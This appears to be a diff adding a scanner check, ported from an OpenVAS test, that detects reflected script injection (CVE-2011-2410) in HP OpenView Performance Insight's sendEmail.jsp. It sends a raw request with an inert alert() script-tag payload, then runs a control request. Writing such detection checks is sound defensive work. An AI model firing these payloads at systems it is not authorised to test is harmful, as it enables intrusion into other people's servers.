@@ -1,0 +1,103 @@
+# HP OpenView Performance Insight 5.3 – 5.41.002 — reflected HTML/script injection
+# through the request path of /jsp/sendEmail.jsp (CVE-2011-2410; the advisory,
+# HPSBMA02681 / BID 49096, also lists CVE-2011-2406 and CVE-2011-2407 for the
+# same build range).
+#
+# Ported from OpenVAS/Greenbone NVT
+#   2011/gb_hp_performance_insight_49096.nasl
+#   (OID 1.3.6.1.4.1.25623.1.0.103200, GPL-2.0-only)
+#
+# Detection (QoD 75, response analysis; the payload is inert in the response):
+#   1. GET /jsp/sendEmail.jsp"><script>alert('<marker>')</script> (raw request
+#      line, verbatim, not re-encoded by an HTTP client) with a per-run marker;
+#      the page must echo it unescaped right after the <body bgcolor= attribute.
+#   2. Control: the same payload on a path that is not sendEmail.jsp must NOT
+#      come back in that <body bgcolor= context, so a catch-all page that
+#      reflects every URL is not reported (fail-closed: no control answer, no
+#      finding).
+#
+# Better than the NASL: it fixes the marker string (vt-xss-test), so any page
+# that happens to reflect that literal matches; this feed uses a per-run random
+# marker and adds the non-sendEmail.jsp control.
+uid: 08bcbdc8-939a-4417-b2dd-b6266df28824
+name: "HP OpenView Performance Insight sendEmail.jsp path HTML/script injection (CVE-2011-2410)"
+description: |
+  Detects HP OpenView Performance Insight 5.3 to 5.41.002, whose
+  /jsp/sendEmail.jsp page copies the requested path into the body tag of its
+  reply without escaping. The test requests the page with a harmless script tag
+  that carries a random per-run marker appended to the path and confirms the tag
+  comes back unescaped inside the page's body tag. It then sends the same
+  payload to a path that is not sendEmail.jsp; a server that reflects every URL
+  that way is not reported. Nothing is stored on the server, and the script in
+  the request is never run by the test.
+cves: [CVE-2011-2410, CVE-2011-2406, CVE-2011-2407]
+cvss: 4.3 # NVD publishes only v2 base scores for these CVEs; 4.3 is CVE-2011-2410 (the reflected XSS proven here)
+severity: medium
+category: xss
+confidence_base: 0.30
+tags: [hp, openview, performance-insight, ovpi, xss, html-injection]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://nvd.nist.gov/vuln/detail/CVE-2011-2410"
+  - "https://nvd.nist.gov/vuln/detail/CVE-2011-2406"
+  - "https://nvd.nist.gov/vuln/detail/CVE-2011-2407"
+  - "https://www.securityfocus.com/bid/49096"
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      let m = "noctis" + rand_hex(10);
+      #{ marker: m }
+    store_as: g
+
+  # Pre-initialise so a closed port / non-OVPI host cannot abort the verdict.
+  - id: init_probe
+    action: set_var
+    var_name: probe
+    var_value: false
+
+  - id: init_ctl
+    action: set_var
+    var_name: ctl
+    var_value: false
+
+  # ── 1. Payload on the vulnerable page (verbatim request line) ─────────────
+  - id: probe
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET /jsp/sendEmail.jsp\"><script>alert('{{g.marker}}')</script> HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    store_as: probe
+
+  # ── 2. Control: same payload on an unrelated path ─────────────────────────
+  - id: control
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET /jsp/{{g.marker}}.jsp\"><script>alert('{{g.marker}}')</script> HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    condition: "type_of(probe) == \"map\" && probe.connected"
+    store_as: ctl
+
+  - id: verdict
+    action: script
+    code: |
+      let needle = "<body bgcolor=\"<script>alert('" + g.marker + "')</script>";
+      let hit = type_of(probe) == "map" && probe.connected && type_of(probe.banner) == "string"
+                && stridx(probe.banner, needle) >= 0;
+      let ctl_ok = type_of(ctl) == "map" && ctl.connected;
+      let ctl_reflects = ctl_ok && type_of(ctl.banner) == "string" && stridx(ctl.banner, "<body bgcolor=\"<script>") >= 0;
+      #{ ok: hit && ctl_ok && !ctl_reflects, proof: if hit { "<body bgcolor=\"<script>alert('" + g.marker + "')</script>" } else { "" } }
+    store_as: v
+
+  - id: confirm
+    action: match
+    source: v.proof
+    pattern: '^<body bgcolor=.<script>alert\(.noctis[0-9a-f]+.\)</script>$'
+    condition: "v.ok"
+    on_match:
+      finding:
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "GET /jsp/sendEmail.jsp\"><script>alert('{{g.marker}}')</script> returned the tag unescaped right after <body bgcolor=; the same payload on /jsp/{{g.marker}}.jsp was not reflected in that context"
+      stop: true
